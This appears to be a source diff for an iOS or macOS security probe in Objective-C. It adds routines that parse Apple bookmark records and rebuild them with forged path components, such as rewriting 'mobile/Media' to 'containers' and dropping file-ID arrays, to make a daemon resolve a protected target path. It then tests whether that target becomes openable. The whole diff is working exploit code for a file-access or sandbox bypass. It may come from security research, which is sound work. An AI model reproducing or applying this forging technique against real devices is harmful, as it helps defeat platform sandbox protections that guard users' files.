@@ -969,6 +969,185 @@ static NSData *RebuildWithKey(NSData *src, uint32_t key, NSData *newRec,
     return outBM;
 }
 
+#pragma mark - record graph (TOC keys and array children)
+
+/// Record payload at any offset, TOC key or array child. Offsets are relative to the
+/// bookmark header, exactly as the TOC stores them.
+static NSData *BMRecordAt(NSData *bm, uint32_t off, uint32_t *outType, BOOL *outOK) {
+    BOOL ok = YES;
+    uint32_t hdr = BMRead32(bm, 12, &ok);
+    if (outOK) *outOK = NO;
+    if (!ok || off == UINT32_MAX || hdr + off + 8 > bm.length) return nil;
+    NSUInteger base = hdr + off;
+    uint32_t len  = BMRead32(bm, base, &ok);
+    uint32_t type = BMRead32(bm, base + 4, &ok);
+    if (!ok || base + 8 + len > bm.length) return nil;
+    if (outType) *outType = type;
+    if (outOK) *outOK = YES;
+    return [bm subdataWithRange:NSMakeRange(base + 8, len)];
+}
+
+/// Child offsets of an array record (type 0x0601). A slim bookmark keeps the path
+/// components here, one string record per component, and no TOC key reaches them.
+static NSArray<NSNumber *> *BMChildren(NSData *bm, uint32_t off) {
+    uint32_t type = 0;
+    BOOL ok = NO;
+    NSData *rec = BMRecordAt(bm, off, &type, &ok);
+    if (!ok || type != 0x0601) return @[];
+    NSMutableArray *kids = [NSMutableArray array];
+    for (NSUInteger i = 0; i + 4 <= rec.length; i += 4) {
+        uint32_t v = 0;
+        [rec getBytes:&v range:NSMakeRange(i, 4)];
+        [kids addObject:@(OSSwapLittleToHostInt32(v))];
+    }
+    return kids;
+}
+
+/// Every TOC entry with the table it came from; duplicate keys across tables are kept.
+static NSArray<NSDictionary *> *BMTOCEntries(NSData *bm) {
+    NSMutableArray *out = [NSMutableArray array];
+    BOOL ok = YES;
+    uint32_t hdr = BMRead32(bm, 12, &ok);
+    if (!ok) return out;
+    uint32_t tocOff = BMRead32(bm, hdr, &ok);
+    int guard = 0, table = 0;
+    while (tocOff && ok && guard++ < 8) {
+        NSUInteger t = hdr + tocOff;
+        uint32_t next  = BMRead32(bm, t + 12, &ok);
+        uint32_t count = BMRead32(bm, t + 16, &ok);
+        if (!ok || count > 256) break;
+        for (uint32_t i = 0; i < count; i++) {
+            NSUInteger e = t + 20 + i * 12;
+            uint32_t k = BMRead32(bm, e, &ok), o = BMRead32(bm, e + 4, &ok);
+            if (!ok) break;
+            [out addObject:@{ @"key": @(k), @"off": @(o), @"table": @(table) }];
+        }
+        tocOff = next;
+        table++;
+    }
+    return out;
+}
+
+/// BMEmit, but the replacement set is every leaf offset in `repl` with its own type.
+static uint32_t BMEmitMulti(NSData *src, NSUInteger hdr, uint32_t oldOff,
+                            NSMutableData *body, NSMutableDictionary *memo,
+                            NSDictionary *repl, NSDictionary *types, BOOL *bad) {
+    if (*bad) return 0;
+    NSData *leaf = repl[@(oldOff)];
+    if (leaf) {
+        uint32_t t = [types[@(oldOff)] unsignedIntValue];
+        return BMAppend(body, t, leaf.bytes, (uint32_t)leaf.length);
+    }
+    NSNumber *seen = memo[@(oldOff)];
+    if (seen) return seen.unsignedIntValue;
+
+    BOOL ok = YES;
+    NSUInteger base = hdr + oldOff;
+    uint32_t len  = BMRead32(src, base, &ok);
+    uint32_t type = BMRead32(src, base + 4, &ok);
+    if (!ok || base + 8 + len > src.length) { *bad = YES; return 0; }
+
+    uint32_t newOff;
+    if (type == 0x0601) {
+        NSMutableArray *children = [NSMutableArray array];
+        for (uint32_t i = 0; i + 4 <= len; i += 4) {
+            uint32_t c = BMRead32(src, base + 8 + i, &ok);
+            if (!ok) { *bad = YES; return 0; }
+            [children addObject:@(BMEmitMulti(src, hdr, c, body, memo, repl, types, bad))];
+            if (*bad) return 0;
+        }
+        NSMutableData *offs = [NSMutableData data];
+        for (NSNumber *n in children) {
+            uint32_t v = OSSwapHostToLittleInt32(n.unsignedIntValue);
+            [offs appendBytes:&v length:4];
+        }
+        newOff = BMAppend(body, 0x0601, offs.bytes, (uint32_t)offs.length);
+    } else {
+        newOff = BMAppend(body, type, (const uint8_t *)src.bytes + base + 8, len);
+    }
+    memo[@(oldOff)] = @(newOff);
+    return newOff;
+}
+
+/// Rebuild with several leaves replaced at once, keyed by their old offsets. One pass is
+/// required because each rebuild renumbers every offset.
+static NSData *RebuildLeaves(NSData *src, NSDictionary *repl, NSDictionary *types,
+                             NSString **err) {
+    BOOL ok = YES;
+    uint32_t hdr = BMRead32(src, 12, &ok);
+    if (!ok || hdr < 16 || hdr > src.length) { if (err) *err = @"bad header"; return nil; }
+
+    NSMutableArray *tocIDs = [NSMutableArray array], *tocEntries = [NSMutableArray array];
+    uint32_t tocOff = BMRead32(src, hdr, &ok);
+    int guard = 0;
+    while (tocOff && ok && guard++ < 8) {
+        NSUInteger t = hdr + tocOff;
+        uint32_t tid = BMRead32(src, t + 8, &ok), next = BMRead32(src, t + 12, &ok);
+        uint32_t count = BMRead32(src, t + 16, &ok);
+        if (!ok || count > 256) { if (err) *err = @"bad TOC"; return nil; }
+        NSMutableArray *ents = [NSMutableArray array];
+        for (uint32_t i = 0; i < count; i++) {
+            NSUInteger e = t + 20 + i * 12;
+            uint32_t k = BMRead32(src, e, &ok), o = BMRead32(src, e + 4, &ok);
+            if (!ok) { if (err) *err = @"bad TOC entry"; return nil; }
+            [ents addObject:@[@(k), @(o)]];
+        }
+        [tocIDs addObject:@(tid)];
+        [tocEntries addObject:ents];
+        tocOff = next;
+    }
+    if (!tocIDs.count) { if (err) *err = @"no TOC"; return nil; }
+
+    NSMutableData *body = [NSMutableData data];
+    uint32_t zero = 0;
+    [body appendBytes:&zero length:4];
+    NSMutableDictionary *memo = [NSMutableDictionary dictionary];
+    BOOL bad = NO;
+    NSMutableArray *newEntries = [NSMutableArray array];
+    for (NSArray *ents in tocEntries) {
+        NSMutableArray *ne = [NSMutableArray array];
+        for (NSArray *kv in ents) {
+            uint32_t k = [kv[0] unsignedIntValue], o = [kv[1] unsignedIntValue];
+            uint32_t n = BMEmitMulti(src, hdr, o, body, memo, repl, types, &bad);
+            if (bad) { if (err) *err = @"record walk failed"; return nil; }
+            [ne addObject:@[@(k), @(n)]];
+        }
+        [newEntries addObject:ne];
+    }
+
+    NSMutableArray *tocOffsets = [NSMutableArray array];
+    for (NSUInteger i = 0; i < newEntries.count; i++) {
+        while (body.length % 4) { uint8_t z = 0; [body appendBytes:&z length:1]; }
+        [tocOffsets addObject:@(body.length)];
+        NSArray *ne = newEntries[i];
+        uint32_t count = (uint32_t)ne.count, size = 20 + count * 12 - 8;
+        uint32_t magic = 0xfffffffe, tid = [tocIDs[i] unsignedIntValue], next = 0, v;
+        v = OSSwapHostToLittleInt32(size);  [body appendBytes:&v length:4];
+        v = OSSwapHostToLittleInt32(magic); [body appendBytes:&v length:4];
+        v = OSSwapHostToLittleInt32(tid);   [body appendBytes:&v length:4];
+        v = OSSwapHostToLittleInt32(next);  [body appendBytes:&v length:4];
+        v = OSSwapHostToLittleInt32(count); [body appendBytes:&v length:4];
+        for (NSArray *kv in ne) {
+            v = OSSwapHostToLittleInt32([kv[0] unsignedIntValue]); [body appendBytes:&v length:4];
+            v = OSSwapHostToLittleInt32([kv[1] unsignedIntValue]); [body appendBytes:&v length:4];
+            v = 0; [body appendBytes:&v length:4];
+        }
+    }
+    for (NSUInteger i = 0; i + 1 < tocOffsets.count; i++) {
+        uint32_t nextOff = OSSwapHostToLittleInt32([tocOffsets[i + 1] unsignedIntValue]);
+        [body replaceBytesInRange:NSMakeRange([tocOffsets[i] unsignedIntValue] + 12, 4)
+                        withBytes:&nextOff length:4];
+    }
+    uint32_t firstTOC = OSSwapHostToLittleInt32([tocOffsets[0] unsignedIntValue]);
+    [body replaceBytesInRange:NSMakeRange(0, 4) withBytes:&firstTOC length:4];
+
+    NSMutableData *outBM = [NSMutableData dataWithBytes:src.bytes length:hdr];
+    [outBM appendData:body];
+    uint32_t total = OSSwapHostToLittleInt32((uint32_t)outBM.length);
+    [outBM replaceBytesInRange:NSMakeRange(4, 4) withBytes:&total length:4];
+    return outBM;
+}
+
 /// Resolve and report which URL came back - the whole point of the swap tests is WHICH
 /// path the daemon hands back, not merely whether it succeeded.
 
@@ -2129,9 +2308,114 @@ NSDictionary *hd_probe_forged_bookmark(NSString *target) {
         }
     }
 
+    // The URL a slim bookmark resolves lives in array records (0x1004/0x1005): each is
+    // a list of child offsets, one string record per path component. No TOC key reaches
+    // those children, which is why rewriting the TOC text changed nothing — the daemon
+    // kept resolving the same URL. Walk the children and rewrite the components.
+    NSMutableArray *childrenDump = [NSMutableArray array];
+    NSMutableArray *leafCandidates = [NSMutableArray array];
+    NSMutableSet *seenOffsets = [NSMutableSet set];
+    for (NSDictionary *ent in BMTOCEntries(bm)) {
+        uint32_t off = [ent[@"off"] unsignedIntValue];
+        if ([seenOffsets containsObject:@(off)]) continue;
+        NSArray *kids = BMChildren(bm, off);
+        if (!kids.count) continue;
+        [seenOffsets addObject:@(off)];
+        NSMutableArray *dump = [NSMutableArray array];
+        for (NSNumber *c in kids) {
+            uint32_t ct = 0;
+            BOOL cok = NO;
+            NSData *crec = BMRecordAt(bm, c.unsignedIntValue, &ct, &cok);
+            if (!cok) {
+                [dump addObject:@{ @"off": c, @"error": @"unreadable" }];
+                continue;
+            }
+            NSString *txt = [[NSString alloc] initWithData:crec encoding:NSUTF8StringEncoding];
+            [dump addObject:@{ @"off": c, @"type": @(ct), @"len": @(crec.length),
+                               @"text": txt ?: @"", @"preview": TokenPreview(crec) }];
+            if (txt.length && ([txt containsString:@"mobile"] ||
+                               [txt containsString:@"Media"]))
+                [leafCandidates addObject:@{ @"off": c, @"type": @(ct),
+                                             @"text": txt, @"key": ent[@"key"] }];
+        }
+        [childrenDump addObject:@{ @"key": ent[@"key"], @"off": @(off),
+                                   @"children": dump }];
+    }
+
+    for (NSDictionary *leaf in leafCandidates) {
+        uint32_t off = [leaf[@"off"] unsignedIntValue];
+        uint32_t type = [leaf[@"type"] unsignedIntValue];
+        for (NSString *cand in variants(leaf[@"text"] ?: @"")) {
+            NSString *err = nil;
+            NSData *forged =
+                RebuildLeaves(bm, @{ @(off): [cand dataUsingEncoding:NSUTF8StringEncoding] },
+                              @{ @(off): @(type) }, &err);
+            if (!forged) {
+                [attempts addObject:@{ @"key": leaf[@"key"], @"child": @(off),
+                                       @"candidate": cand, @"state": @"error",
+                                       @"error": err ?: @"rebuild failed" }];
+                continue;
+            }
+            NSMutableDictionary *a = [AttemptBookmark(forged, canonical) mutableCopy];
+            a[@"key"] = leaf[@"key"];
+            a[@"child"] = @(off);
+            a[@"candidate"] = cand;
+            [attempts addObject:a];
+        }
+    }
+    // One pass over every component, because mobile and Media must change together:
+    // private/var/mobile/Media -> private/var/containers/.
+    if (leafCandidates.count) {
+        NSMutableDictionary *repl = [NSMutableDictionary dictionary];
+        NSMutableDictionary *types = [NSMutableDictionary dictionary];
+        for (NSDictionary *leaf in leafCandidates) {
+            uint32_t off = [leaf[@"off"] unsignedIntValue];
+            NSString *txt = leaf[@"text"] ?: @"";
+            NSString *rep = txt;
+            if ([txt isEqualToString:@"mobile"]) rep = @"containers";
+            else if ([txt isEqualToString:@"Media"]) rep = @"";
+            else if (txt.length && [txt containsString:relBase])
+                rep = [txt stringByReplacingOccurrencesOfString:relBase withString:relTarget];
+            else if (txt.length && [txt containsString:@"mobile"])
+                rep = [txt stringByReplacingOccurrencesOfString:@"mobile" withString:@"containers"];
+            repl[@(off)] = [rep dataUsingEncoding:NSUTF8StringEncoding];
+            types[@(off)] = leaf[@"type"];
+        }
+        NSString *err = nil;
+        NSData *forged = RebuildLeaves(bm, repl, types, &err);
+        if (!forged) {
+            [attempts addObject:@{ @"key": @(-2), @"candidate": @"all component records",
+                                   @"state": @"error", @"error": err ?: @"rebuild failed" }];
+        } else {
+            NSMutableDictionary *a = [AttemptBookmark(forged, canonical) mutableCopy];
+            a[@"key"] = @(-2);
+            a[@"candidate"] = @"all component records";
+            [attempts addObject:a];
+        }
+    }
+    // Last resort: drop the file-ID arrays so resolution has to fall back to the path
+    // text records, which this time are rewritten to the target.
+    NSData *dropped = RebuildWithKey(bm, 0x1004, nil, 0, YES, nil);
+    if (dropped) dropped = RebuildWithKey(dropped, 0x1005, nil, 0, YES, nil);
+    for (NSString *cand in dropped ? @[relTarget, canonical] : @[]) {
+        NSData *d2 = RebuildWithKey(dropped, 0x2002,
+                                    [cand dataUsingEncoding:NSUTF8StringEncoding],
+                                    0x0101, NO, nil);
+        if (!d2) continue;
+        NSString *url = [NSString stringWithFormat:@"file://%@/", canonical];
+        d2 = RebuildWithKey(d2, 0x2005, [url dataUsingEncoding:NSUTF8StringEncoding],
+                            0x0901, NO, nil);
+        if (!d2) continue;
+        NSMutableDictionary *a = [AttemptBookmark(d2, canonical) mutableCopy];
+        a[@"key"] = @(-3);
+        a[@"candidate"] = cand;
+        [attempts addObject:a];
+    }
+
     BOOL won = VerifyOpenable(canonical);
     return @{ @"ok": @(won), @"target": canonical, @"base": base,
-              @"records": records, @"pathKeys": pathKeys, @"attempts": attempts,
+              @"records": records, @"pathKeys": pathKeys,
+              @"children": childrenDump, @"attempts": attempts,
               @"openableAfter": @(won),
               @"error": won ? @"" : @"no forged bookmark made the target openable" };
 }
